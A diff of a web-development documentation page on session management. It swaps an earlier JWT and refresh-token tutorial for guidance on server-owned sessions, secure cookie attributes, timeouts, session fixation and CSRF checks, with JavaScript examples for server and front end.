@@ -2,1081 +2,376 @@
 title: Session
 layout: doc
 slug: session
+reviewed: 2026-12-24
 ---
 
 # Session
 
-HTTP forgets you the moment a request finishes. Sessions are how the web pretends otherwise — and getting that pretence right is the difference between "stayed logged in for a week" and "got silently signed out mid-checkout."
-
-## Glossary
-
-- **Session:** the illusion of continuity layered on top of stateless HTTP — the server (or a token) remembering who you are between requests.
-- **JWT (JSON Web Token):** a signed, base64-encoded payload of user claims that a server can verify without a database lookup.
-- **IdP (Identity Provider):** an external authority such as Google, Okta, or Auth0 that proves who the user is and issues tokens on the app's behalf.
-- **Silent auth:** refreshing a session in the background (typically via a hidden iframe or refresh-token call) without prompting the user.
-- **Refresh-token rotation:** issuing a brand-new refresh token every time one is used and invalidating the old one, so a stolen token has a short shelf life.
-- **Sliding timeout:** a session expiry that resets on user activity — opposite of an absolute timeout, which expires N hours after login no matter what.
-
-## Detailed Description
-
-Session management addresses the fundamental challenge of maintaining user state in stateless HTTP environments. Web applications need to remember three things across requests, reloads, and browser restarts:
-
-- **Who you are** (authentication).
-- **What you're doing** (application state — cart, form drafts, navigation).
-- **Your preferences** (personalization — theme, language, notifications).
-
-All three must be balanced against security (token theft, XSS, CSRF), performance (minimising server roundtrips) and user experience (no unexpected logouts, no lost data, consistent state across tabs). Traditional server-rendered apps store everything server-side with session cookies, but modern SPAs distribute state across client storage (localStorage, sessionStorage, cookies) and server sessions, requiring careful orchestration.
-
-The three-layer session architecture separates concerns:
-
-1. **Application Session** — client-side state for UI preferences, shopping cart, form drafts, and navigation history. Lives in localStorage / sessionStorage / IndexedDB, survives page reloads, may persist across browser sessions.
-2. **Authentication Session** — your auth provider (Auth0, Okta, your own server) tracking the logged-in user. Refresh tokens sit in HTTP-only cookies, access tokens stay short-lived (~15 min) in memory, refresh tokens last 30 days and rotate on use. Silent authentication via a hidden iframe refreshes tokens before they expire.
-3. **Identity Provider Session** — Google / Facebook / Microsoft SSO remembering the user's login. Enables single sign-on across many apps, controlled by the IdP rather than your code, and logging out requires hitting the IdP's logout endpoint.
-
-These layers interact — IdP session enables Auth session creation, Auth session gates Application session access — but expire independently, causing logout confusion ("I was just logged into Gmail, why did your app log me out?").
-
-Token-based authentication using JWTs replaces session IDs: **Access Tokens** (short-lived 15-60min, included in Authorization header for API requests, contains user claims encoded in JWT payload, stateless server validation via signature checking no database lookup, expires quickly limiting damage if stolen), **Refresh Tokens** (long-lived 30-90 days, stored in HTTP-only cookies preventing JavaScript access, used exclusively to obtain new access tokens via `/oauth/token` endpoint, rotates on each use invalidating old token, server tracks in database enabling revocation). Access tokens stay in memory (JavaScript variable, React state) never localStorage avoiding XSS theft—if attacker injects script they can't read HTTP-only refresh token cookie. Silent authentication refreshes access tokens before expiration using hidden iframe calling `/authorize` with `prompt=none` parameter, seamlessly maintaining session without user interruption.
-
-Storage strategies balance security, persistence, and scope:
-
-- **Cookies** — HTTP-only / Secure / SameSite cookies for refresh tokens. ~4KB limit, sent automatically with same-origin requests, vulnerable to CSRF (so pair with CSRF tokens), scoped to domain/path, shared across tabs, survive browser restart if persistent.
-- **localStorage** — 5-10MB, persists across restarts, shared by all tabs of the same origin, observable via the `storage` event. **Vulnerable to XSS — never put tokens here.** Ideal for user preferences (theme, language), cart data, draft content.
-- **sessionStorage** — 5-10MB, scoped to a single tab, cleared on tab close, isolated between tabs. Ideal for wizard progress, temporary filters, and other tab-specific state.
-- **IndexedDB** — 50MB+, async key-value store with indexes and transactions. Ideal for offline data caching and large structured datasets.
-
-The XSS rule is the load-bearing one: an injected `<script>` can read everything in localStorage, but it cannot read an HTTP-only cookie.
-
-Cross-tab synchronization keeps multiple windows consistent: BroadcastChannel API sends messages to all tabs (logout in one tab logs out all tabs, cart update reflects everywhere, permission changes propagate), localStorage storage event fires when other tabs modify localStorage (listen for token changes indicating logout/login), SharedWorker maintains single background process coordinating tabs (centralized token refresh avoiding race conditions, single WebSocket connection shared across tabs), ServiceWorker intercepts all fetch requests applying consistent authentication (inject access token into API requests, refresh token if expired, logout all tabs on 401). Without synchronization, user logs out in Tab A but Tab B remains "logged in" with expired token causing confusing 401 errors.
-
-Token rotation prevents replay attacks: each refresh token use returns new access token + new refresh token invalidating old refresh token (refresh token A → access token B + refresh token C, using refresh token A again fails), server tracks refresh token family (issued_token → used_by_token → used_by_token forming chain), detects reuse (old refresh token used indicates potential theft), revokes entire family (logout all sessions for that user across all devices), rotating refresh tokens limits damage window (stolen token only valid until next rotation ~15min). Implementation requires database storage tracking (token_id, user_id, family_id, created_at, expires_at, revoked_at), refresh endpoint validates token family, atomic token rotation preventing race conditions.
-
-Silent authentication maintains sessions transparently: access token expires in 15min, application checks expiration before API calls, triggers refresh 5min before expiry, creates hidden iframe calling `/authorize` with `prompt=none` (skips login UI if Auth session valid), receives new tokens via postMessage, updates access token in memory, continues API request seamlessly. User never sees login prompt as long as Auth session (refresh token) valid. Fallback to full login if Auth session expired (refresh token invalid), redirect to `/login` with `return_url` preserving navigation intent, after login redirect back to original page, restore application state from sessionStorage.
-
-Session timeout strategies balance security vs UX: **Absolute timeout** (30-day maximum regardless of activity, refresh token expires forcing re-login, prevents indefinite sessions), **Sliding timeout** (extends session on activity, "remember me" checkbox enables longer absolute timeout 90 days vs 30 days, last_activity timestamp updates on API calls, logout if inactive >30min), **Hybrid approach** (sliding timeout up to absolute maximum, activity extends up to 2 hours, absolute maximum 30 days, balances convenience and security). Implement activity tracking (mouse/keyboard listeners update last_activity localStorage, before API call check Date.now() - last_activity > 30min, if inactive too long logout locally, server validates timestamp preventing client manipulation).
-
-Cross-domain session management for multi-domain SPAs (app.example.com, shop.example.com, blog.example.com sharing authentication): **Push approach** (main domain maintains WebSocket connection to auth server, other domains embed iframe from main domain, iframe postMessage sends tokens to parent window, all domains stay synchronized), **Poll approach** (each domain polls auth server every 5min checking session validity, /session/status endpoint returns logged-in state, creates new session if IdP session valid, race condition window between domains), **Subdomain cookie sharing** (set refresh token cookie with domain=.example.com, accessible across all subdomains, requires all subdomains on same root domain, doesn't work for completely different domains app.com and shop.net). Third-party cookie deprecation (Safari ITP, Chrome Privacy Sandbox) breaks iframe approach—fallback to server-side session tracking with client polling.
+> - The server keeps the record, the browser keeps an id it cannot read
+> - Two deadlines and one early end, all decided on the server
+> - The front end knows who is signed in and never holds the proof
 
 ## Key Insight
 
-Session management balances *stateless* authentication (JWTs for API authorization) with *stateful* user experience (preferences, cart, form drafts surviving reloads). The trick is layered storage: HTTP-only cookies for security-critical auth tokens, localStorage for persistent preferences, sessionStorage for tab-specific state, and a server session for anything truly sensitive. On top of that you need token rotation, silent refresh, and cross-tab sync so the user never sees a re-login prompt or loses data.
+A session is the server's memory of who you are between requests, found again through an id that the browser sends each time. HTTP treats every request as the first one, so without that id you would log in on every click.
+
+While it lasts, the id is worth as much as a password. That leaves three questions: who can read it, when it stops working, and who can end it early. The good answers are all on the server. An agent that sees only the front-end repository answers with `localStorage`, because that is the only place it can reach.
+
+## Detailed Description
+
+Anything that must outlive a request has to be kept somewhere. Three things usually do, and they belong in different places:
+
+- **Who you are.** On the server, found through a cookie. This is the session.
+- **Work in progress.** A draft or a wizard step goes in `sessionStorage`, which belongs to one tab and ends with it.
+- **Preferences.** Theme and language go in `localStorage`. Nobody can impersonate you with them.
+
+This page is about the first. How you prove who you are is [Authentication](authentication.html). The session starts once that has succeeded.
+
+### Where it sits
+
+The templates have no server, so none of them has a session. In five of the eight, `src/utils/api` stands in for a backend and keeps the todos in `localStorage`, in one list for everybody who uses that browser. When a real backend replaces it, the session touches few places:
+
+- **The server** owns the record and the cookie.
+- **`src/utils/api.js`** is the only front-end file that knows what a 401 means.
+- **`src/state/session/`** is a new domain beside `todo` and `config`. It holds a status, and the user's id and name.
+- **[Containers](container.html)** read that domain. Components under `src/ui` get a name to draw.
+
+Nothing on the front-end side holds the id. The browser adds the cookie to every same-origin `fetch` without any code of yours.
+
+### Who holds the truth
+
+| | The browser holds | End it now? | Choose it when |
+| --- | --- | --- | --- |
+| **Server record** | A random id in a cookie | Yes, delete the record | Your own API is on the same site |
+| **Sealed cookie** | The user's data, signed or encrypted | No, it runs until it expires | You have no store, and a short life is fine |
+| **Token pair** | An access token in memory, a refresh token in a cookie | At the next refresh | The API is on another site |
+
+Start with the first row. RFC 10017, the current advice on OAuth in browser apps, says that simple applications are too often "made needlessly complex by using OAuth to replace the concept of session management".
+
+If a provider does issue tokens to you, a small backend can keep them and give the browser a cookie instead. That is the backend for frontend, one of the jobs of a [proxy](proxy.html).
+
+### What the cookie line decides
+
+```http
+Set-Cookie: __Host-sid=Zk3v...; Max-Age=43200; Path=/; Secure; HttpOnly; SameSite=Lax
+```
+
+- **`HttpOnly`** hides the value from JavaScript. An injected script can still send requests while the page is open, but it cannot take the id away.
+- **`Secure`** keeps it off plain HTTP. Chrome and Firefox make an exception for `localhost`, so do not remove it for development. Safari makes none and needs local HTTPS.
+- **`SameSite=Lax`** keeps it out of requests from other sites, except when somebody follows a link to yours.
+- **`__Host-`** makes the browser insist on `Secure`, `Path=/` and no `Domain`. Another subdomain can neither receive this cookie nor plant one.
+- **`Max-Age`** tells the browser when to forget. It is not a timeout, because anyone can send an old value.
+
+`SameSite` is about the site, not the origin. In a test for this page, Chromium 159 withheld a `Lax` cookie when a form was posted from another domain, and sent it when the form was on `shop.` and the target on `app.` of the same domain. So a neighbouring subdomain can still forge requests (CSRF, cross-site request forgery). The `Sec-Fetch-Site` request header tells the server which of these it is looking at, so check it on every change.
+
+### Two deadlines and an early end
+
+- **Idle.** The session ends after a time without requests. This covers the laptop left open.
+- **Absolute.** It ends some hours after login, however busy it was. This limits a stolen id.
+- **Early.** Logout deletes the record at once. A changed password or a lost phone deletes every record of that user.
+
+NIST's 2025 guideline recommends at most 30 days for a basic sign-in, and at most 24 hours with one idle hour where two factors are required. Choose your pair and write it down, or an agent will invent one.
+
+The id also has to change at login. Otherwise anyone who knew the visitor's old id shares the signed-in session. This attack is called session fixation.
+
+An identity provider keeps a session of its own. Logging out of your app does not log anybody out of Google, so the next "Continue with Google" may let them straight back in.
+
+### What an agent gets wrong here
+
+Ask for "keep the user signed in after a reload" in a front-end repository. The fix is a response header, written in a repository the agent does not have. What it can see is a variable that loses its value and a storage API that does not. So the token goes into `localStorage`, and the demo works.
+
+Development adds a second push. With the app on port 3000 and the API on 4000, the browser sees two origins. The cookie now needs `credentials: "include"` and CORS headers, and until both are right the login looks broken. A token just works. One `server.proxy` entry in `vite.config.js` puts both behind one origin and removes the reason to switch.
 
 ## Code Examples
 
-### Basic Example: Token-Based Authentication with Refresh
+### Basic Example: a session the server owns
 
-Simple JWT authentication with automatic token refresh:
+Use your framework's session library in production. Read this version to know what to look for in it.
 
-```javascript
-// ===== auth.js =====
-// Authentication service managing tokens
+```js
+// server/session.js, on web-standard Request and Response
+import { randomBytes } from "node:crypto";
+import { store } from "./store.js"; // Redis or a table: get, set, touch, delete
 
-class AuthService {
-  constructor() {
-    this.accessToken = null;
-    this.refreshTokenTimeout = null;
-  }
-  
-  // Login with credentials
-  async login(email, password) {
-    const response = await fetch('/api/auth/login', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      credentials: 'include', // Send cookies
-      body: JSON.stringify({ email, password })
-    });
-    
-    if (!response.ok) {
-      throw new Error('Login failed');
-    }
-    
-    const { accessToken, expiresIn } = await response.json();
-    
-    // Store access token in memory (NOT localStorage)
-    this.accessToken = accessToken;
-    
-    // Refresh token stored in HTTP-only cookie (set by server)
-    // Schedule refresh before expiration
-    this.scheduleTokenRefresh(expiresIn);
-    
-    return accessToken;
-  }
-  
-  // Refresh access token using refresh token cookie
-  async refreshAccessToken() {
-    try {
-      const response = await fetch('/api/auth/refresh', {
-        method: 'POST',
-        credentials: 'include' // Send refresh token cookie
-      });
-      
-      if (!response.ok) {
-        throw new Error('Refresh failed');
-      }
-      
-      const { accessToken, expiresIn } = await response.json();
-      this.accessToken = accessToken;
-      this.scheduleTokenRefresh(expiresIn);
-      
-      return accessToken;
-    } catch (error) {
-      // Refresh failed - logout user
-      this.logout();
-      throw error;
-    }
-  }
-  
-  // Schedule token refresh 5 minutes before expiration
-  scheduleTokenRefresh(expiresIn) {
-    // Clear existing timeout
-    if (this.refreshTokenTimeout) {
-      clearTimeout(this.refreshTokenTimeout);
-    }
-    
-    // Refresh 5 minutes (300s) before expiration
-    const refreshTime = (expiresIn - 300) * 1000;
-    
-    this.refreshTokenTimeout = setTimeout(() => {
-      this.refreshAccessToken();
-    }, refreshTime);
-  }
-  
-  // Logout (clear tokens)
-  async logout() {
-    // Clear access token from memory
-    this.accessToken = null;
-    
-    // Clear refresh timeout
-    if (this.refreshTokenTimeout) {
-      clearTimeout(this.refreshTokenTimeout);
-    }
-    
-    // Call logout endpoint to clear refresh token cookie
-    await fetch('/api/auth/logout', {
-      method: 'POST',
-      credentials: 'include'
-    });
-  }
-  
-  // Get current access token (refresh if needed)
-  async getAccessToken() {
-    if (!this.accessToken) {
-      // No token - try to refresh from cookie
-      try {
-        await this.refreshAccessToken();
-      } catch {
-        return null;
-      }
-    }
-    
-    return this.accessToken;
-  }
-  
-  // Check if user is authenticated
-  isAuthenticated() {
-    return this.accessToken !== null;
-  }
+const MINUTE = 60_000;
+const IDLE = 30 * MINUTE;
+const ABSOLUTE = 12 * 60 * MINUTE;
+
+const cookie = (value, maxAge) =>
+  `__Host-sid=${value}; Max-Age=${maxAge}; Path=/; Secure; HttpOnly; SameSite=Lax`;
+
+const readId = (request) =>
+  request.headers.get("cookie")?.match(/(?:^|; )__Host-sid=([\w-]+)/)?.[1];
+
+export async function startSession(user) {
+  const id = randomBytes(32).toString("base64url"); // new at every login
+  const now = Date.now();
+  await store.set(id, { userId: user.id, startedAt: now, lastSeen: now });
+  return cookie(id, ABSOLUTE / 1000);
 }
 
-export const authService = new AuthService();
+export async function readSession(request) {
+  const id = readId(request);
+  const session = id && (await store.get(id));
+  if (!session) return null;
 
-
-// ===== api.js =====
-// API client with automatic token injection
-
-async function apiCall(url, options = {}) {
-  // Get access token
-  const token = await authService.getAccessToken();
-  
-  if (!token) {
-    throw new Error('Not authenticated');
+  const now = Date.now();
+  if (now - session.lastSeen > IDLE || now - session.startedAt > ABSOLUTE) {
+    await store.delete(id);
+    return null;
   }
-  
-  // Inject Authorization header
-  const headers = {
-    ...options.headers,
-    'Authorization': `Bearer ${token}`
-  };
-  
-  const response = await fetch(url, {
-    ...options,
-    headers
+  await store.touch(id, now); // updates lastSeen, never creates a record
+  return session;
+}
+
+export async function endSession(request) {
+  await store.delete(readId(request)); // this is the logout, and no record is fine too
+  return cookie("", 0); // this is tidying up
+}
+
+export const isForged = (request) =>
+  !["GET", "HEAD"].includes(request.method) &&
+  request.headers.get("sec-fetch-site") !== "same-origin";
+```
+
+Three details are easy to lose when this is rewritten:
+
+- **`touch` must not create.** A request that is still running during a logout would otherwise write the session back.
+- **One function builds the cookie.** The browser only clears a cookie when the attributes fit, so login and logout must not differ.
+- **`isForged` runs before every route.** It also refuses a request with no `Sec-Fetch-Site` header. Major browsers have sent it since March 2023.
+
+### Practical Example: the front end's half
+
+The session is one resource: `POST /session` signs in, `GET` asks who this is, `DELETE` signs out. The answer to `GET` is a user or `null`, so "nobody" is not an error.
+
+```js
+// src/state/session/session.initial.js, a new domain beside todo/ and config/
+const initialSessionState = {
+  status: "unknown", // then "signedIn" or "signedOut"
+  user: null, // { id, name }
+  error: "",
+};
+```
+
+```js
+// src/state/session/session.operations.js, in the style of todo.operations.js
+export function* readSession() {
+  try {
+    const response = yield call(fetchApi, "/session");
+    const user = yield response.json();
+    yield put(readSessionSuccess(user)); // a user: signedIn, null: signedOut
+  } catch (error) {
+    yield put(readSessionError(error.toString())); // status stays "unknown"
+  }
+}
+```
+
+```js
+// src/utils/api.js, once a server replaces the mock
+export default async function fetchApi(path, { method = "GET", body } = {}) {
+  const response = await fetch(`/api${path}`, {
+    method,
+    headers: { "Content-Type": "application/json" },
+    body: body && JSON.stringify(body),
   });
-  
-  // Handle 401 Unauthorized - token expired
-  if (response.status === 401) {
-    try {
-      // Try to refresh token
-      await authService.refreshAccessToken();
-      
-      // Retry request with new token
-      const newToken = await authService.getAccessToken();
-      headers.Authorization = `Bearer ${newToken}`;
-      
-      return fetch(url, { ...options, headers });
-    } catch {
-      // Refresh failed - logout
-      authService.logout();
-      window.location.href = '/login';
-    }
+  if (response.status === 401 && path !== "/session") {
+    window.location.assign("/login"); // a full load also empties the store
   }
-  
+  if (!response.ok) throw new Error(`${method} ${path}: ${response.status}`);
   return response;
 }
-
-
-// ===== Server (Node.js/Express) =====
-const express = require('express');
-const jwt = require('jsonwebtoken');
-const cookieParser = require('cookie-parser');
-
-const app = express();
-app.use(cookieParser());
-app.use(express.json());
-
-const ACCESS_TOKEN_SECRET = 'your-access-token-secret';
-const REFRESH_TOKEN_SECRET = 'your-refresh-token-secret';
-
-// In-memory refresh token store (use Redis in production)
-const refreshTokens = new Set();
-
-// Login endpoint
-app.post('/api/auth/login', (req, res) => {
-  const { email, password } = req.body;
-  
-  // Validate credentials (simplified)
-  if (email === 'user@example.com' && password === 'password') {
-    const user = { id: 1, email };
-    
-    // Generate access token (15 minutes)
-    const accessToken = jwt.sign(user, ACCESS_TOKEN_SECRET, {
-      expiresIn: '15m'
-    });
-    
-    // Generate refresh token (30 days)
-    const refreshToken = jwt.sign(user, REFRESH_TOKEN_SECRET, {
-      expiresIn: '30d'
-    });
-    
-    // Store refresh token
-    refreshTokens.add(refreshToken);
-    
-    // Set refresh token as HTTP-only cookie
-    res.cookie('refreshToken', refreshToken, {
-      httpOnly: true,  // Prevents JavaScript access (XSS protection)
-      secure: true,    // HTTPS only
-      sameSite: 'strict', // CSRF protection
-      maxAge: 30 * 24 * 60 * 60 * 1000 // 30 days
-    });
-    
-    // Send access token in response
-    res.json({
-      accessToken,
-      expiresIn: 900 // 15 minutes in seconds
-    });
-  } else {
-    res.status(401).json({ error: 'Invalid credentials' });
-  }
-});
-
-// Refresh endpoint
-app.post('/api/auth/refresh', (req, res) => {
-  const refreshToken = req.cookies.refreshToken;
-  
-  if (!refreshToken || !refreshTokens.has(refreshToken)) {
-    return res.status(401).json({ error: 'Invalid refresh token' });
-  }
-  
-  jwt.verify(refreshToken, REFRESH_TOKEN_SECRET, (err, user) => {
-    if (err) {
-      return res.status(403).json({ error: 'Token expired' });
-    }
-    
-    // Generate new access token
-    const accessToken = jwt.sign(
-      { id: user.id, email: user.email },
-      ACCESS_TOKEN_SECRET,
-      { expiresIn: '15m' }
-    );
-    
-    res.json({
-      accessToken,
-      expiresIn: 900
-    });
-  });
-});
-
-// Logout endpoint
-app.post('/api/auth/logout', (req, res) => {
-  const refreshToken = req.cookies.refreshToken;
-  
-  // Remove refresh token from store
-  refreshTokens.delete(refreshToken);
-  
-  // Clear cookie
-  res.clearCookie('refreshToken');
-  res.json({ message: 'Logged out' });
-});
 ```
 
-### Practical Example: Cross-Tab Session Synchronization
+Look for what is missing: no token, no `Authorization` header, no expiry timer. A failed request is not a sign-out either: somebody without signal is still signed in, so show the error and offer a retry.
 
-Keep authentication state synchronized across browser tabs:
+### Advanced Example: one refresh at a time, in every tab
 
-```javascript
-// ===== sessionSync.js =====
-// Cross-tab session synchronization
+This is for the third row of the table only. The refresh token is in a cookie, and the server replaces it on every use. An old one that comes back looks like theft, and the usual reaction is to end the session. Two of your own tabs can cause that.
 
-class SessionSync {
-  constructor() {
-    this.channel = new BroadcastChannel('auth-channel');
-    this.setupListeners();
-  }
-  
-  setupListeners() {
-    // Listen for messages from other tabs
-    this.channel.addEventListener('message', (event) => {
-      const { type, data } = event.data;
-      
-      switch (type) {
-        case 'LOGIN':
-          this.handleRemoteLogin(data);
-          break;
-        case 'LOGOUT':
-          this.handleRemoteLogout();
-          break;
-        case 'TOKEN_REFRESH':
-          this.handleRemoteTokenRefresh(data);
-          break;
-      }
-    });
-    
-    // Also listen for localStorage changes (fallback for older browsers)
-    window.addEventListener('storage', (event) => {
-      if (event.key === 'logout-event') {
-        this.handleRemoteLogout();
-      }
-    });
-  }
-  
-  // Broadcast login to other tabs
-  broadcastLogin(accessToken) {
-    this.channel.postMessage({
-      type: 'LOGIN',
-      data: { accessToken }
-    });
-  }
-  
-  // Broadcast logout to other tabs
-  broadcastLogout() {
-    // BroadcastChannel
-    this.channel.postMessage({ type: 'LOGOUT' });
-    
-    // localStorage fallback (triggers storage event in other tabs)
-    localStorage.setItem('logout-event', Date.now().toString());
-    localStorage.removeItem('logout-event');
-  }
-  
-  // Broadcast token refresh to other tabs
-  broadcastTokenRefresh(accessToken) {
-    this.channel.postMessage({
-      type: 'TOKEN_REFRESH',
-      data: { accessToken }
-    });
-  }
-  
-  handleRemoteLogin(data) {
-    authService.accessToken = data.accessToken;
-    window.dispatchEvent(new CustomEvent('auth-state-changed', {
-      detail: { authenticated: true }
-    }));
-  }
-  
-  handleRemoteLogout() {
-    authService.accessToken = null;
-    window.location.href = '/login';
-  }
-  
-  handleRemoteTokenRefresh(data) {
-    authService.accessToken = data.accessToken;
-  }
+```js
+let accessToken = null; // memory only, gone after a reload
+let refreshing = null;
+
+async function refresh() {
+  const response = await fetch("/api/refresh", { method: "POST" });
+  if (!response.ok) throw new Error("The session has ended");
+  ({ accessToken } = await response.json());
+  return accessToken;
 }
 
-export const sessionSync = new SessionSync();
-
-
-// ===== Enhanced AuthService with cross-tab sync =====
-class AuthService {
-  async login(email, password) {
-    const response = await fetch('/api/auth/login', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      credentials: 'include',
-      body: JSON.stringify({ email, password })
-    });
-    
-    const { accessToken, expiresIn } = await response.json();
-    this.accessToken = accessToken;
-    this.scheduleTokenRefresh(expiresIn);
-    
-    // Broadcast login to other tabs
-    sessionSync.broadcastLogin(accessToken);
-    
-    return accessToken;
-  }
-  
-  async logout() {
-    this.accessToken = null;
-    
-    if (this.refreshTokenTimeout) {
-      clearTimeout(this.refreshTokenTimeout);
-    }
-    
-    // Broadcast logout to other tabs BEFORE server call
-    sessionSync.broadcastLogout();
-    
-    await fetch('/api/auth/logout', {
-      method: 'POST',
-      credentials: 'include'
-    });
-  }
-  
-  async refreshAccessToken() {
-    const response = await fetch('/api/auth/refresh', {
-      method: 'POST',
-      credentials: 'include'
-    });
-    
-    const { accessToken, expiresIn } = await response.json();
-    this.accessToken = accessToken;
-    this.scheduleTokenRefresh(expiresIn);
-    
-    // Broadcast token refresh to other tabs
-    sessionSync.broadcastTokenRefresh(accessToken);
-    
-    return accessToken;
-  }
-}
-
-
-// ===== SharedWorker approach (alternative) =====
-// Centralizes token refresh across all tabs
-
-// shared-worker.js
-let accessToken = null;
-let refreshTimeout = null;
-const connections = [];
-
-self.addEventListener('connect', (event) => {
-  const port = event.ports[0];
-  connections.push(port);
-  
-  port.addEventListener('message', async (e) => {
-    const { type, data } = e.data;
-    
-    switch (type) {
-      case 'LOGIN':
-        accessToken = data.accessToken;
-        scheduleRefresh(data.expiresIn);
-        broadcastToAll({ type: 'TOKEN_UPDATED', accessToken });
-        break;
-        
-      case 'LOGOUT':
-        accessToken = null;
-        clearTimeout(refreshTimeout);
-        broadcastToAll({ type: 'LOGGED_OUT' });
-        break;
-        
-      case 'GET_TOKEN':
-        port.postMessage({ type: 'TOKEN', accessToken });
-        break;
-    }
-  });
-  
-  port.start();
-  
-  // Send current token to new connection
-  if (accessToken) {
-    port.postMessage({ type: 'TOKEN', accessToken });
-  }
-});
-
-function broadcastToAll(message) {
-  connections.forEach(port => port.postMessage(message));
-}
-
-async function scheduleRefresh(expiresIn) {
-  clearTimeout(refreshTimeout);
-
-  // Cache the outer expiresIn to schedule the timer, then rename the
-  // refreshed value on the inside so we don't shadow the parameter.
-  refreshTimeout = setTimeout(async () => {
-    // Refresh token
-    const response = await fetch('/api/auth/refresh', {
-      credentials: 'include'
-    });
-    const { accessToken: newToken, expiresIn: nextExpiresIn } = await response.json();
-
-    accessToken = newToken;
-    scheduleRefresh(nextExpiresIn);
-    broadcastToAll({ type: 'TOKEN_UPDATED', accessToken: newToken });
-  }, (expiresIn - 300) * 1000);
-}
-
-
-// Main app using SharedWorker
-const worker = new SharedWorker('shared-worker.js');
-
-worker.port.addEventListener('message', (event) => {
-  const { type, accessToken } = event.data;
-  
-  if (type === 'TOKEN_UPDATED') {
-    authService.accessToken = accessToken;
-  } else if (type === 'LOGGED_OUT') {
-    window.location.href = '/login';
-  }
-});
-
-worker.port.start();
-```
-
-### Advanced Example: Session Persistence with Activity Tracking
-
-Implement sliding timeout with activity tracking and state persistence:
-
-```javascript
-// ===== sessionManager.js =====
-// Advanced session management with activity tracking
-
-class SessionManager {
-  constructor() {
-    this.ACTIVITY_TIMEOUT = 30 * 60 * 1000; // 30 minutes
-    this.ABSOLUTE_TIMEOUT = 30 * 24 * 60 * 60 * 1000; // 30 days
-    
-    this.lastActivity = Date.now();
-    this.sessionStart = Date.now();
-    
-    this.setupActivityTracking();
-    this.setupSessionChecks();
-    this.restoreSession();
-  }
-  
-  setupActivityTracking() {
-    // Track user activity
-    const activityEvents = ['mousedown', 'keydown', 'scroll', 'touchstart'];
-    
-    const updateActivity = () => {
-      this.lastActivity = Date.now();
-      this.persistActivity();
-    };
-    
-    // Throttle activity updates (max once per minute)
-    let throttleTimeout = null;
-    const throttledUpdate = () => {
-      if (!throttleTimeout) {
-        updateActivity();
-        throttleTimeout = setTimeout(() => {
-          throttleTimeout = null;
-        }, 60000);
-      }
-    };
-    
-    activityEvents.forEach(event => {
-      window.addEventListener(event, throttledUpdate, { passive: true });
-    });
-  }
-  
-  setupSessionChecks() {
-    // Check session validity every minute
-    setInterval(() => {
-      this.checkSessionValidity();
-    }, 60000);
-    
-    // Check when tab becomes visible (user returns)
-    document.addEventListener('visibilitychange', () => {
-      if (!document.hidden) {
-        this.checkSessionValidity();
-      }
-    });
-  }
-  
-  checkSessionValidity() {
-    const now = Date.now();
-    const inactiveDuration = now - this.lastActivity;
-    const sessionDuration = now - this.sessionStart;
-    
-    // Check activity timeout (sliding)
-    if (inactiveDuration > this.ACTIVITY_TIMEOUT) {
-      this.handleTimeout('Activity timeout - logged out due to inactivity');
-      return;
-    }
-    
-    // Check absolute timeout
-    if (sessionDuration > this.ABSOLUTE_TIMEOUT) {
-      this.handleTimeout('Session expired - please login again');
-      return;
-    }
-    
-    // Warn user if approaching timeout (5 minutes remaining)
-    const timeUntilTimeout = this.ACTIVITY_TIMEOUT - inactiveDuration;
-    if (timeUntilTimeout < 5 * 60 * 1000 && timeUntilTimeout > 4 * 60 * 1000) {
-      this.showTimeoutWarning(timeUntilTimeout);
-    }
-  }
-  
-  handleTimeout(message) {
-    // Clear session
-    authService.logout();
-    this.clearPersistedSession();
-    
-    // Redirect to login with message
-    const returnUrl = encodeURIComponent(window.location.pathname);
-    window.location.href = `/login?message=${encodeURIComponent(message)}&return=${returnUrl}`;
-  }
-  
-  showTimeoutWarning(remainingTime) {
-    const minutes = Math.floor(remainingTime / 60000);
-    
-    // Show notification/modal
-    console.warn(`Session will expire in ${minutes} minutes`);
-    
-    // Could trigger UI notification
-    window.dispatchEvent(new CustomEvent('session-timeout-warning', {
-      detail: { remainingTime }
-    }));
-  }
-  
-  // Persist activity timestamp
-  persistActivity() {
-    localStorage.setItem('session_last_activity', this.lastActivity.toString());
-  }
-  
-  // Restore session on page load
-  restoreSession() {
-    const savedActivity = localStorage.getItem('session_last_activity');
-    const savedStart = localStorage.getItem('session_start');
-    
-    if (savedActivity) {
-      this.lastActivity = parseInt(savedActivity);
-    }
-    
-    if (savedStart) {
-      this.sessionStart = parseInt(savedStart);
-    } else {
-      this.sessionStart = Date.now();
-      localStorage.setItem('session_start', this.sessionStart.toString());
-    }
-    
-    // Check if session is still valid
-    this.checkSessionValidity();
-  }
-  
-  clearPersistedSession() {
-    localStorage.removeItem('session_last_activity');
-    localStorage.removeItem('session_start');
-  }
-  
-  // Extend session (called after successful re-authentication)
-  extendSession() {
-    this.sessionStart = Date.now();
-    this.lastActivity = Date.now();
-    localStorage.setItem('session_start', this.sessionStart.toString());
-    this.persistActivity();
-  }
-}
-
-export const sessionManager = new SessionManager();
-
-
-// ===== Application state persistence =====
-// Persist user state across sessions
-
-class StatePersistence {
-  constructor() {
-    this.STORAGE_KEY = 'app_state';
-  }
-  
-  // Save application state
-  saveState(state) {
-    try {
-      const serialized = JSON.stringify({
-        ...state,
-        timestamp: Date.now()
-      });
-      localStorage.setItem(this.STORAGE_KEY, serialized);
-    } catch (error) {
-      console.error('Failed to save state:', error);
-    }
-  }
-  
-  // Restore application state
-  restoreState() {
-    try {
-      const serialized = localStorage.getItem(this.STORAGE_KEY);
-      
-      if (!serialized) {
-        return null;
-      }
-      
-      const state = JSON.parse(serialized);
-      const age = Date.now() - state.timestamp;
-      
-      // Ignore state older than 7 days
-      if (age > 7 * 24 * 60 * 60 * 1000) {
-        this.clearState();
-        return null;
-      }
-      
-      return state;
-    } catch (error) {
-      console.error('Failed to restore state:', error);
-      return null;
-    }
-  }
-  
-  // Clear persisted state
-  clearState() {
-    localStorage.removeItem(this.STORAGE_KEY);
-  }
-  
-  // Auto-save state on changes (debounced).
-  // Returns { schedule, flush, dispose } so callers can hook the
-  // beforeunload listener up *and* tear it down again on unmount.
-  setupAutoSave(getStateFunction, debounceMs = 1000) {
-    let saveTimeout = null;
-
-    const flush = () => {
-      clearTimeout(saveTimeout);
-      saveTimeout = null;
-      this.saveState(getStateFunction());
-    };
-
-    const schedule = () => {
-      clearTimeout(saveTimeout);
-      saveTimeout = setTimeout(flush, debounceMs);
-    };
-
-    // Save before page unload (synchronously, not via the debounce).
-    const handleBeforeUnload = () => flush();
